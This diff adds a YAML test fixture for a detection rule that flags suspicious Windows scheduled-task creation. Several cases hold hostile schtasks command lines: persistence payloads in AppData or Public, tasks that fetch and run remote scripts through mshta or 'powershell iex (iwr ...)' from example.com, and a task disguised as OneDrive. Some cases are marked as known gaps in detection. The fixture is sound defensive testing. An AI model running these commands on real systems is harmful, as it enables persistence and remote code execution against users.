@@ -1,0 +1,78 @@
+cases:
+- name: payload in AppData
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn Updater /tr C:\Users\amy\AppData\Roaming\u.exe /sc onlogon
+    ParentImage: C:\Windows\explorer.exe
+- name: payload in Public
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks.exe /Create /SC MINUTE /MO 5 /TN Sync /TR C:\Users\Public\s.vbs
+    ParentImage: C:\Windows\explorer.exe
+- name: task in Program Files
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn Backup /tr "C:\Program Files\Backup\b.exe" /sc daily
+    ParentImage: C:\Windows\explorer.exe
+- name: query only
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /query /tn \Users\Public\test
+    ParentImage: C:\Windows\explorer.exe
+- name: OneDrive updater
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn OneDrive /tr C:\Users\amy\AppData\Local\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe /sc daily
+    ParentImage: C:\Windows\explorer.exe
+- name: task registered from an XML file
+  expect: known_gap
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn Updater /xml C:\ProgramData\t.xml
+    ParentImage: C:\Windows\explorer.exe
+- name: task runs a remote script through mshta (seen in EVTX-ATTACK-SAMPLES)
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks.exe /Create /sc MINUTE /MO 60 /TN MSOFFICE_ /TR "mshta.exe https://example.com/Injection.txt" /F
+    ParentImage: C:\Windows\System32\mshta.exe
+- name: mshta URL hidden behind the excluded OneDrive path
+  expect: alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn OneDrive /tr "mshta.exe https://example.com/a.hta C:\Users\amy\AppData\Local\Microsoft\OneDrive\OneDriveStandaloneUpdater.exe" /sc daily
+    ParentImage: C:\Windows\explorer.exe
+- name: mshta running a local file from Program Files
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn Inventory /tr "mshta.exe C:\PROGRA~1\Inventory\report.hta" /sc weekly
+    ParentImage: C:\Windows\explorer.exe
+- name: browser opening an intranet page
+  expect: no_alert
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn Dashboard /tr "msedge.exe --kiosk https://intranet.example.com/status" /sc onlogon
+    ParentImage: C:\Windows\explorer.exe
+- name: remote script through PowerShell instead of mshta
+  expect: known_gap
+  events:
+  - EventID: 1
+    Image: C:\Windows\System32\schtasks.exe
+    CommandLine: schtasks /create /tn Sync /tr "powershell.exe iex (iwr https://example.com/a.ps1)" /sc hourly
+    ParentImage: C:\Windows\explorer.exe
